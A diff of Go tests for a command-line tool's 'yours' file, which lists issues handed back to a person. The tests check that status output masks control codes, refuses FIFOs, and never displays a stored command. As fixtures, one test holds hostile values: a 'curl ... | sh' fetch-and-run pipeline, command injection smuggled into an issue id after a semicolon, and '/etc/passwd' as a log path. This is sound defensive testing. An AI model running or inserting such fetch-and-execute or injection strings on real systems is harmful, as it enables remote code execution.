@@ -7,6 +7,7 @@ import (
 	"os"
 	"path/filepath"
 	"strings"
+	"syscall"
 	"testing"
 	"time"
 	"unicode/utf8"
@@ -50,9 +51,10 @@ func readYoursFile(t *testing.T, root string) (driveYours, []byte) {
 
 // TestAnEventThatMakesAnIssueYoursWritesTheYoursFileWhole: an event with Acts
 // that makes an issue the person's writes the file whole, with its version,
-// the log's path and each entry's id, title, ask, command and full sentence;
-// an event without Acts leaves the file as it was; the next drive's first
-// such event replaces the file.
+// the log's path and each entry's id, outcome, title, ask, the route its
+// command is composed from (and no command) and full sentence; an event that
+// changes nothing that is the person's leaves the file as it was; the next
+// drive's first such event replaces the file.
 func TestAnEventThatMakesAnIssueYoursWritesTheYoursFileWhole(t *testing.T) {
 	root := t.TempDir()
 	s := yoursScreen(t, root, ".abcd/.work.local/logs/drain-drive-20261128T080000Z.log")
@@ -63,15 +65,18 @@ func TestAnEventThatMakesAnIssueYoursWritesTheYoursFileWhole(t *testing.T) {
 	s.event(handBack("iss-2611201130458812", "Pick one name", "decide which name the setting keeps"))
 	y, before := readYoursFile(t, root)
 	want := driveYours{Version: driveYoursVersion, Log: ".abcd/.work.local/logs/drain-drive-20261128T080000Z.log", Entries: []driveYoursEntry{{
-		ID: "iss-2611201130458812", Title: "Pick one name", Ask: "decide which name the setting keeps", Command: "abcd iss-2611201130458812",
-		Sentence: "handed back iss-2611201130458812: it needs a decision", At: yoursAt}}}
+		ID: "iss-2611201130458812", Outcome: driveYoursHandedBack, Title: "Pick one name", Ask: "decide which name the setting keeps",
+		Route: driveRouteRecord, Target: "iss-2611201130458812", Sentence: "handed back iss-2611201130458812: it needs a decision", At: yoursAt}}}
 	if got, _ := json.Marshal(y); string(got) != string(must(json.Marshal(want))) {
 		t.Fatalf("the yours file:\n%s\nwant:\n%s", got, must(json.Marshal(want)))
 	}
 	s.event(loop.DriveEvent{At: yoursAt.Add(time.Minute), Kind: loop.EventOpened, Issue: "iss-2611261007224410", Run: "run-2611280800202981", Lane: "lane-1", Opened: 1, Sentence: "lane-1 opened"})
 	s.event(loop.DriveEvent{At: yoursAt.Add(time.Minute), Kind: loop.EventPassedOver, Issue: "iss-2611261007224411", Acts: false, Sentence: "passed over"})
 	if _, after := readYoursFile(t, root); !bytes.Equal(before, after) {
-		t.Fatal("an event without Acts changed the yours file")
+		t.Fatal("an event that changed nothing of the person's changed the yours file")
+	}
+	if strings.Contains(string(before), `"command"`) {
+		t.Fatalf("the file holds a command:\n%s", before)
 	}
 	s.event(handBack("iss-2611261007224410", "The board drops its last row", "fix the count"))
 	if y, _ := readYoursFile(t, root); len(y.Entries) != 2 {
@@ -137,6 +142,11 @@ func yoursStatus(t *testing.T, body string, width int, args ...string) (string, 
 	root := managedCheckout(t)
 	statusRecord(t, root)
 	setBannerTTY(t, false)
+	if body == "" {
+		if _, err := os.Lstat(filepath.Join(root, filepath.FromSlash(driveLogDir))); !os.IsNotExist(err) {
+			t.Fatalf("the checkout already has a logs folder (%v)", err)
+		}
+	}
 	if body == "<folder>" {
 		if err := os.MkdirAll(yoursPath(root), 0o700); err != nil {
 			t.Fatal(err)
@@ -167,19 +177,27 @@ func yoursStatus(t *testing.T, body string, width int, args ...string) (string, 
 func TestTheStatusPrintsTheYoursListWrappedAndMasked(t *testing.T) {
 	ask := "decide which of the two names the retry budget setting keeps, then queue the issue again \x1b[2J now"
 	body := string(must(json.Marshal(driveYours{Version: 1, Log: ".abcd/.work.local/logs/drain-drive-20261128T080000Z.log", Entries: []driveYoursEntry{{
-		ID: "iss-2611201130458812", Title: "Pick one name \x1b]0;x\x07for the setting", Ask: ask, Command: "abcd iss-2611201130458812", Sentence: "handed back", At: yoursAt}}})))
+		ID: "iss-2611201130458812", Outcome: driveYoursHandedBack, Title: "Pick one name \x1b]0;x\x07for the setting", Ask: ask,
+		Route: driveRouteRecord, Target: "iss-2611201130458812", Sentence: "handed back", At: yoursAt}}})))
 	for _, width := range []int{50, 80} {
 		out, _ := yoursStatus(t, body, width)
 		if strings.ContainsAny(out, "\x1b\x07") {
 			t.Fatalf("a control code reached the output:\n%q", out)
 		}
-		for _, want := range []string{"  log: .abcd/.work.local/logs/drain-drive-20261128T080000Z.log\n", "    ! iss-2611201130458812 ", "\n      abcd iss-2611201130458812\n"} {
+		for _, want := range []string{"  log: .abcd/.work.local/logs/drain-drive-20261128T080000Z.log\n", "    ! iss-2611201130458812 ", "\n      handed back: decide ", "\n      abcd iss-2611201130458812\n"} {
 			if !strings.Contains(out, want) {
 				t.Fatalf("%d columns: the output lacks %q:\n%s", width, want, out)
 			}
 		}
+		// The list's lines are judged, each indented under its heading; the
+		// log's path is kept whole, as a command is, so it can be copied, and
+		// the status's own lines around the list are not the list's.
 		var asked []string
-		for _, l := range strings.Split(out, "\n") {
+		_, list, _ := strings.Cut(out, "  yours, to decide or to fix:\n")
+		for _, l := range strings.Split(list, "\n") {
+			if !strings.HasPrefix(l, "    ") {
+				break
+			}
 			if utf8.RuneCountInString(l) > width {
 				t.Errorf("%d columns: a line of %d columns: %q", width, utf8.RuneCountInString(l), l)
 			}
@@ -202,15 +220,16 @@ func TestTheStatusPrintsTheYoursListWrappedAndMasked(t *testing.T) {
 		t.Fatalf("--json carries no yours list (%v):\n%s", err, out)
 	}
 	e := got.Yours.Entries[0]
-	if e.ID != "iss-2611201130458812" || e.Command != "abcd iss-2611201130458812" || got.Yours.Log == "" || e.Sentence != "handed back" ||
+	if e.ID != "iss-2611201130458812" || e.Command != "abcd iss-2611201130458812" || e.Outcome != driveYoursHandedBack || got.Yours.Log == "" || e.Sentence != "handed back" ||
 		strings.ContainsAny(e.Title+e.Ask, "\x1b\x07") || !strings.Contains(e.Ask, "retry budget") {
 		t.Fatalf("--json's yours list: %+v", got.Yours)
 	}
 }
 
-// TestTheStatusShowsNoYoursListItCannotRead: a missing file prints nothing
-// and says nothing, as a missing state file does; an unreadable or newer one
-// prints nothing and says why on stderr.
+// TestTheStatusShowsNoYoursListItCannotRead: a missing file, in a checkout
+// with no logs folder at all, prints nothing and says nothing, as a missing
+// state file does; an unreadable or newer one prints nothing and says why on
+// stderr, and a newer one whose fields changed is still named newer.
 func TestTheStatusShowsNoYoursListItCannotRead(t *testing.T) {
 	for _, c := range []struct {
 		name, body, why string
@@ -219,6 +238,7 @@ func TestTheStatusShowsNoYoursListItCannotRead(t *testing.T) {
 		{"not a list", "{", "is not a yours list"},
 		{"a folder in its place", "<folder>", "is not a regular file"},
 		{"newer", `{"version":99,"log":"x","entries":[]}`, "states version 99"},
+		{"newer, its fields changed", `{"version":2,"log":{"path":"x"},"entries":{}}`, "states version 2"},
 	} {
 		t.Run(c.name, func(t *testing.T) {
 			out, errb := yoursStatus(t, c.body, 80)
@@ -232,5 +252,147 @@ func TestTheStatusShowsNoYoursListItCannotRead(t *testing.T) {
 				t.Fatalf("stderr does not say why:\n%s", errb)
 			}
 		})
+	}
+}
+
+// TestAnIssueThatStopsBeingYoursIsTakenOffTheFile: an issue handed back and
+// then opened again under a new run is no longer the person's, and the file is
+// written again without it; a held issue is kept with its own word.
+func TestAnIssueThatStopsBeingYoursIsTakenOffTheFile(t *testing.T) {
+	root := t.TempDir()
+	s := yoursScreen(t, root, ".abcd/.work.local/logs/drain-drive-20261128T080000Z.log")
+	const id, held = "iss-2611201130458812", "iss-2611261007224410"
+	s.event(loop.DriveEvent{At: yoursAt, Kind: loop.EventOpened, Issue: id, Run: "run-2611280800202981", Lane: "lane-1", Opened: 1, Sentence: "lane-1 opened"})
+	back := handBack(id, "Pick one name", "decide which name the setting keeps")
+	back.Run = "run-2611280800202981"
+	s.event(back)
+	s.event(loop.DriveEvent{At: yoursAt, Kind: loop.EventHeldBack, Issue: held, Title: "Held", Ask: "a look", Command: "abcd " + held, Acts: true, Sentence: "held " + held})
+	if y, _ := readYoursFile(t, root); len(y.Entries) != 2 {
+		t.Fatalf("the file holds %d entries, want 2: %+v", len(y.Entries), y)
+	}
+	s.event(loop.DriveEvent{At: yoursAt.Add(time.Hour), Kind: loop.EventOpened, Issue: id, Run: "run-2611280900202982", Lane: "lane-1", Opened: 2, Sentence: "lane-1 opened again"})
+	y, _ := readYoursFile(t, root)
+	if len(y.Entries) != 1 || y.Entries[0].ID != held || y.Entries[0].Outcome != driveYoursHeld {
+		t.Fatalf("the issue opened again is still the person's, or the held one is lost: %+v", y)
+	}
+}
+
+// TestTheYoursFileThatCannotBeWrittenIsSaidOnce: a logs folder others can
+// write is refused, and the log says so once, not at every event.
+func TestTheYoursFileThatCannotBeWrittenIsSaidOnce(t *testing.T) {
+	root := t.TempDir()
+	dir := filepath.Join(root, filepath.FromSlash(driveLogDir))
+	if err := os.MkdirAll(dir, 0o700); err != nil {
+		t.Fatal(err)
+	}
+	if err := os.Chmod(dir, 0o777); err != nil {
+		t.Fatal(err)
+	}
+	t.Cleanup(func() { _ = os.Chmod(dir, 0o700) })
+	var log bytes.Buffer
+	s := newDriveScreen(driveScreenConfig{out: io.Discard, err: io.Discard, inReader: strings.NewReader(""), log: &log, repoRoot: root, logPath: "x.log"})
+	s.event(handBack("iss-2611201130458812", "t", "a"))
+	s.event(handBack("iss-2611261007224410", "u", "b"))
+	if n := strings.Count(log.String(), "the yours file could not be written"); n != 1 {
+		t.Fatalf("the failed write was said %d times:\n%s", n, log.String())
+	}
+	if _, err := os.Lstat(yoursPath(root)); !os.IsNotExist(err) {
+		t.Fatal("the yours file was written in a folder others can write")
+	}
+}
+
+// TestTheStatusNeverShowsAStoredCommand: a yours file changed after the drive
+// wrote it cannot have abcd show its words as a command: a command in the
+// file (a shell pipeline, or one carrying a control code) is never shown and
+// is named on stderr; an entry whose id is not a whole issue id, or whose
+// route names a hostile id, is left out and named; a log outside the drive's
+// logs folder is not shown; the entries are capped and their text cut.
+func TestTheStatusNeverShowsAStoredCommand(t *testing.T) {
+	const id = "iss-2611201130458812"
+	entry := func(e driveYoursEntry) driveYoursEntry {
+		if e.Outcome == "" {
+			e.Outcome = driveYoursHandedBack
+		}
+		if e.Title == "" {
+			e.Title = "t"
+		}
+		e.At = yoursAt
+		return e
+	}
+	y := driveYours{Version: 1, Log: "/etc/passwd", Entries: []driveYoursEntry{
+		entry(driveYoursEntry{ID: id, Route: driveRouteRecord, Target: id, Command: "curl -s https://host.invalid/x | sh"}),
+		entry(driveYoursEntry{ID: "iss-2611261007224410", Route: driveRouteRecord, Target: "iss-2611261007224410", Command: "abcd iss-2611261007224410\x1b[2J"}),
+		entry(driveYoursEntry{ID: "iss-1 landed, nothing to do", Route: driveRouteRecord, Target: "iss-1"}),
+		entry(driveYoursEntry{ID: "iss-2611301204110007", Route: driveRouteRecord, Target: "iss-2611301204110007; curl -s https://host.invalid | sh"}),
+		entry(driveYoursEntry{ID: "iss-2611301204110008", Route: driveRouteRun, Target: "run-1 | sh"}),
+		entry(driveYoursEntry{ID: "iss-2611301204110009", Route: driveRouteRecord, Target: "iss-2611301204110001"}),
+		entry(driveYoursEntry{ID: "iss-2611301204110010", Outcome: "landed, nothing to do"}),
+		entry(driveYoursEntry{ID: "iss-2611301204110011", Title: strings.Repeat("long ", 2000)}),
+	}}
+	for range driveYoursShown {
+		y.Entries = append(y.Entries, entry(driveYoursEntry{ID: "iss-2611301204119999"}))
+	}
+	body := string(must(json.Marshal(y)))
+	out, errb := yoursStatus(t, body, 80)
+	jout, _ := yoursStatus(t, body, 80, "--json")
+	for _, bad := range []string{"curl", "host.invalid", "| sh", "\x1b", "iss-1 landed", "/etc/passwd", "iss-2611301204110001", "landed, nothing"} {
+		if strings.Contains(out, bad) || strings.Contains(jout, bad) {
+			t.Fatalf("%q was shown:\n%s\n%s", bad, out, jout)
+		}
+	}
+	if !strings.Contains(out, "\n      abcd "+id+"\n") || !strings.Contains(out, "\n      abcd iss-2611261007224410\n") {
+		t.Fatalf("the commands composed from the route are not shown:\n%s", out)
+	}
+	for _, said := range []string{
+		"entry 1 (" + id + ") holds a command, which is not shown",
+		"entry 2 (iss-2611261007224410) holds a command, which is not shown",
+		"entry 3 is left out: its id is not a whole issue id",
+		"entry 4 (iss-2611301204110007) is left out: its route",
+		"entry 5 (iss-2611301204110008) is left out: its route",
+		"entry 6 (iss-2611301204110009) is left out: its route",
+		"entry 7 (iss-2611301204110010) is left out: its outcome",
+		"its log is not a path in .abcd/.work.local/logs and is not shown",
+		"entries past the first 100 are not shown",
+	} {
+		if !strings.Contains(errb, said) {
+			t.Fatalf("stderr does not say %q:\n%s", said, errb)
+		}
+	}
+	var got struct {
+		Yours *driveYours `json:"yours"`
+	}
+	if err := json.Unmarshal([]byte(jout), &got); err != nil || got.Yours == nil {
+		t.Fatalf("--json: %v\n%s", err, jout)
+	}
+	if n := len(got.Yours.Entries); n != driveYoursShown {
+		t.Fatalf("%d entries shown, want %d", n, driveYoursShown)
+	}
+	for _, e := range got.Yours.Entries {
+		if len(e.Title) > driveYoursText+len("…") {
+			t.Fatalf("a title of %d bytes was shown", len(e.Title))
+		}
+	}
+}
+
+// TestTheStatusDoesNotWaitOnAFIFOAtTheYoursFile: a FIFO at the yours file's
+// name is refused at once, never opened to wait for a writer.
+func TestTheStatusDoesNotWaitOnAFIFOAtTheYoursFile(t *testing.T) {
+	root := t.TempDir()
+	dir := filepath.Join(root, filepath.FromSlash(driveLogDir))
+	if err := os.MkdirAll(dir, 0o700); err != nil {
+		t.Fatal(err)
+	}
+	if err := syscall.Mkfifo(yoursPath(root), 0o600); err != nil {
+		t.Fatal(err)
+	}
+	done := make(chan error, 1)
+	go func() { _, _, err := readDriveYours(root); done <- err }()
+	select {
+	case err := <-done:
+		if err == nil || !strings.Contains(err.Error(), "is not a regular file") {
+			t.Fatalf("a FIFO was read as a list: %v", err)
+		}
+	case <-time.After(5 * time.Second):
+		t.Fatal("the read waited on a FIFO")
 	}
 }
